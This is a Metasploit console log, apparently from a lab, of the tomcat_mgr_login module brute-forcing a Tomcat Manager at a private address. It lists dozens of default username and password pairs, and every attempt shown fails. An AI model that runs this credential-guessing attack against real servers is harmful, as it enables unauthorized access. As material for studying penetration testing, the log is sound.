+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: cxsdk:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:owaspbwa (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ADMIN:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: xampp:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin: (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:toor (Incorrect)
+[1m[34m[*][0m Scanned 1 of 1 hosts (100% complete)
+[1m[34m[*][0m Auxiliary module execution completed
+[4mmsf[0m auxiliary([1m[31mscanner/http/tomcat_mgr_login[0m) [0m> spool of
+[0m
